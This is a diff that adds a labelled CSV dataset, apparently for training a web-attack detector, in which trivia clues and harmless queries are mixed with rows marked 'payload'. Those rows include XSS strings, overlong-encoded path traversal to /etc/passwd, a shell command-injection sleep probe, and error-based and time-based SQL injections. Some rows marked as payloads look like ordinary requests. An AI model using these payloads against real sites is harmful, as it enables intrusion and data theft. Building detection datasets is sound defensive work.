@@ -1,0 +1,59 @@
+Idx,label_name,Sentence
+299313,benign,SELECT COUNT ( whetherID ) FROM partly
+317759,payload,%25c0%25ae%25c0%25ae0x2fetc0x2fissue
+216299,payload,category=Passenger+Car&make=BMW&model=%27%22%3E%3C%2Ftitle%3E%3Cscr<br/>ipt%3Ealert(1337)%3C%2Fscript%3E%3E%3Cmarquee%3E%3Ch1%3EXSS+by+Xylitol%3C%2Fh1%3E%3C%2Fmarquee%3E&co<br/>nd=New&yeara=%27%22%3E%3C%2Ftitle%3E%3Cscript%3Ealert(1337)%3C%2Fscript%3E%3E%3Cmarquee%3E%3Ch1%3EXS<br/>S+by+Xylitol%3C%2Fh1%3E%3C%2Fmarquee%3E&yearb=%27%22%3E%3C%2Ftitle%3E%3Cscript%3Ealert(1337)%3C%2Fsc<br/>ript%3E%3E%3Cmarquee%3E%3Ch1%3EXSS+by+Xylitol%3C%2Fh1%3E%3C%2Fmarquee%3E&milesa=%27%22%3E%3C%2Ftitle<br/>%3E%3Cscript%3Ealert(1337)%3C%2Fscript%3E%3E%3Cmarquee%3E%3Ch1%3EXSS+by+Xylitol%3C%2Fh1%3E%3C%2Fmarq<br/>uee%3E&milesb=%27%22%3E%3C%2Ftitle%3E%3Cscript%3Ealert(1337)%3C%2Fscript%3E%3E%3Cmarquee%3E%3Ch1%3EX<br/>SS+by+Xylitol%3C%2Fh1%3E%3C%2Fmarquee%3E&pricea=%27%22%3E%3C%2Ftitle%3E%3Cscript%3Ealert(1337)%3C%2F<br/>script%3E%3E%3Cmarquee%3E%3Ch1%3EXSS+by+Xylitol%3C%2Fh1%3E%3C%2Fmarquee%3E&priceb=%27%22%3E%3C%2Ftit<br/>le%3E%3Cscript%3Ealert(1337)%3C%2Fscript%3E%3E%3Cmarquee%3E%3Ch1%3EXSS+by+Xylitol%3C%2Fh1%3E%3C%2Fma<br/>rquee%3E&trans=Manual&fuel=Diesel&location=1&srt=price+ASC&p=10
+222185,benign,"(Hi, I'm Danny Nucci)  I played Fabrizio De Rossi, Leonardo DiCaprio's best friend, in this 1997 blockbuster"
+322350,benign,p=amg&amp;sql=b67djvwnva9ik
+361250,benign,SELECT * FROM  ( SELECT shown FROM anything ) 
+359970,benign,In 1935 Professor Arnold Beckman introduced an electronic type of this meter to measure acidity
+560141,benign,It's said Jefferson Davis used to lace this bourbon drink with a tablespoonful of French brandy
+98353,benign,The 1st number with the same amount of letters as its name
+487861,benign,This capital is located in the historical region of New Castile
+323807,benign,It's another name for a filbert
+625600,benign,reviewid=3306
+584270,payload,%3B%20str%3D%24%28echo%20GUASVW%29%3B%20str1%3D%24%7B%23str%7D%3B%20if%20%5B%201%20-ne%20%24%7Bstr1%7D%20%5D%3B%20then%20sleep%200%3B%20else%20sleep%201%3B%20fi%20%23
+568436,payload,"GET, Mozilla/5.0 (compatible; Konqueror/3.5; Linux) KHTML/3.5.8 (like Gecko), no-cache, no-cache, text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5, x-gzip, x-deflate, gzip, deflate, utf-8, utf-8;q=0.5, *;q=0.5, en, localhost:8080, JSESSIONID=D1FF3EA04A2AB16B1E3B7D33A73EB709, close, http://localhost:8080/tienda1/publico/anadir.jsp?id=2&nombre=Jam%F3n+Ib%E9rico&precio=85%2F&cantidad=25&B1=A%F1adir+al+carrito HTTP/1.1"
+389381,payload,mode=change&no=1'%3E%22%3E'%3E%3Cscript%3Ealert(%22XSS%20By<br/>%20kusomiso.com%22)%3C/script%3E
+285300,payload,"GET, Mozilla/5.0 (compatible; Konqueror/3.5; Linux) KHTML/3.5.8 (like Gecko), no-cache, no-cache, text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5, x-gzip, x-deflate, gzip, deflate, utf-8, utf-8;q=0.5, *;q=0.5, en, localhost:8080, JSESSIONID=9857553DA142880B4F8CA9350D42F602, close, http://localhost:8080/tienda1/miembros/imagenes/zarauz.jpg/ HTTP/1.1"
+2585,payload,/etc/smokeping/smokemail
+462152,payload,"Content-Length: 322
+Host: :5001
+Cache-Control: max-age=0
+Sec-Ch-Ua: ""-Not.A/Brand"";v=""8"", ""Chromium"";v=""102""
+Sec-Ch-Ua-Mobile: ?0
+Sec-Ch-Ua-Platform: ""macOS""
+Upgrade-Insecure-Requests: 1
+Origin: http://:5000
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)
+Accept: 
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: navigate
+Sec-Fetch-User: ?1
+Sec-Fetch-Dest: document
+Referer: http://:5000/login
+Accept-Encoding: gzip, deflate
+Accept-Language: en-US,en;q=0.9
+Cookie: session=eyJnZW1pbmlfZXhhbXBsZV93ZWJfZmxhc2tfbG9nZ2VkX2luIjp0cnVlfQ.ZR7ZzQ.x0tpBxMww7W1c7E3LtelLK_4Wmk; HttpOnly; Path=/
+Connection: close
+
+, POST, username=gemini&password=gemini&redirect=%2F%22%29%20AS%20sDbI%20WHERE%207825%3D7825%20OR%20%28SELECT%202%2A%28IF%28%28SELECT%20%2A%20FROM%20%28SELECT%20CONCAT%280x716a716b71%2C%28SELECT%20%28ELT%285659%3D5659%2C1%29%29%29%2C0x716a787871%2C0x78%29%29s%29%2C%208446744073709551610%2C%208446744073709551610%29%29%29--%20Yrxi"
+186730,payload,%f0%80%80%ae%f0%80%80%ae%c1%1c%f0%80%80%ae%f0%80%80%ae%c1%1c%f0%80%80%ae%f0%80%80%ae%c1%1cetc%c1%1cpasswd
+210707,payload,"Accept: 
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9,vi;q=0.8
+Cache-Control: max-age=0
+Host: 
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: none
+Sec-Fetch-User: ?1
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/ Safari/537.36
+Sec-Ch-Ua: ""Google Chrome"";v=""117"", ""Not;A=Brand"";v=""8"", ""Chromium"";v=""117""
+Sec-Ch-Ua-Mobile: ?0
+Sec-Ch-Ua-Platform: ""macOS""
+Referer: http://:5001/search
+Connection: close
+
+, GET, {'query': ""456';(SELECT * FROM (SELECT(SLEEP(5)))hdds)#""}"
